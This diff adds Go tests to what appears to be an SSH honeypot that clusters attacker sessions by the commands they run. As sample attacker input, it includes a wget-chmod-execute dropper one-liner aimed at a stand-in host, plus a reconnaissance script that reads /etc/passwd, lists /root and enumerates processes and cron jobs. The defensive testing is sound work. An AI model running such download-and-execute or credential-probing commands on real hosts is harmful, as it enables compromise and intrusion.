@@ -699,6 +699,79 @@ func TestClusterPayloadFromVite(t *testing.T) {
 	}
 }
 
+// trackScript is a made-up host check script of more than 1 KiB, as one tool runs it over ssh exec.
+var trackScript = func() string {
+	var b strings.Builder
+	for i, c := range []string{"uname -a", "cat /proc/uptime", "cat /proc/sys/kernel/osrelease", "cat /proc/sys/kernel/hostname",
+		"cat /proc/sys/kernel/random/boot_id", "cat /proc/self/status", "ls -l /proc/1/exe", "cat /etc/debian_version", "nproc",
+		"free -m", "df -h /", "id", "whoami", "hostname", "uptime", "cat /etc/os-release", "ls -la /root", "ps aux", "ss -tlnp",
+		"ip a", "cat /etc/passwd", "lscpu", "stat /bin/sh", "which docker", "crontab -l"} {
+		fmt.Fprintf(&b, "%s >/dev/null 2>&1; echo __CHK_%d_$?__; ", c, i+1)
+	}
+	return b.String()
+}()
+
+// TestClusterExecRule: an ssh exec command's template links within the client's /16 (no AS table);
+// a script of 1 KiB or more links in any network. A command from an address that is not the
+// client's links nothing.
+func TestClusterExecRule(t *testing.T) {
+	if len(trackScript) < execGlobalMin {
+		t.Fatalf("the script is %d bytes", len(trackScript))
+	}
+	tr, buf, clk := trackTracker(t)
+	s := &Server{T: tr}
+	run := func(ip, peer, cmd string) string {
+		clk.add(time.Second)
+		a, _ := tr.Resolve(nil, "ssh|"+ip)
+		s.execSignal(a, peer, cmd)
+		return a.ID
+	}
+	const oneLiner = "cd /tmp && wget -q http://192.0.2.1/bins/x86 -O .x && chmod 755 .x && ./.x ssh.exec; rm -f .x"
+	a := run("198.51.100.7", "198.51.100.7:40000", trackScript)
+	b := run("203.0.113.9", "203.0.113.9:40001", trackScript)
+	c := run("192.0.2.10", "192.0.2.10:40002", oneLiner)
+	d := run("203.0.113.50", "203.0.113.50:40003", oneLiner)
+	e := run("192.0.2.77", "192.0.2.77:40004", oneLiner)
+	f := run("198.51.100.20", "10.20.1.10:22", trackScript)
+	if v := viewOf(t, tr, b); v.ClusterID != a || fmt.Sprint(v.ClusterRules) != "[tpl]" {
+		t.Fatalf("one script from two networks: %+v", v)
+	}
+	if viewOf(t, tr, d).ClusterID == c || viewOf(t, tr, e).ClusterID != c {
+		t.Fatal("a one-liner must link within its /16 only")
+	}
+	if viewOf(t, tr, f).ClusterID == a {
+		t.Fatal("an internal address linked")
+	}
+	if l := buf.events("cluster_link"); len(l) != 2 {
+		t.Fatalf("links %v", l)
+	}
+}
+
+// TestClusterExecFromSSH: an ssh exec of a script records its template: a later client in another
+// network that runs the same script joins the session's cluster.
+func TestClusterExecFromSSH(t *testing.T) {
+	s, _ := trackServer(t)
+	ln := netListen(t)
+	go s.ServeSSH(ln, "bwp-db01")
+	web, _ := s.T.Resolve(nil, "fp|192.0.2.95")
+	cl, err := ssh.Dial("tcp", ln.Addr().String(), &ssh.ClientConfig{User: "bwpadmin", Auth: []ssh.AuthMethod{ssh.Password(s.T.Issue(web, "ssh", "bwpadmin@bwp-db01"))},
+		HostKeyCallback: ssh.InsecureIgnoreHostKey(), Timeout: 5 * time.Second})
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer cl.Close()
+	se, err := cl.NewSession()
+	if err != nil {
+		t.Fatal(err)
+	}
+	se.Run(trackScript) // its exit status does not matter
+	b, _ := s.T.Resolve(nil, "ssh|203.0.113.9")
+	s.execSignal(b, "203.0.113.9:40000", trackScript)
+	if v := viewOf(t, s.T, b.ID); v.ClusterID != s.T.Root(web).ID || !slices.Contains(v.ClusterRules, "tpl") {
+		t.Fatalf("the same script elsewhere: %+v", v)
+	}
+}
+
 // TestClusterTemplateFromPlugins: the Vite and Node plug-ins' request events carry the template too.
 func TestClusterTemplateFromPlugins(t *testing.T) {
 	s, buf := trackServer(t)
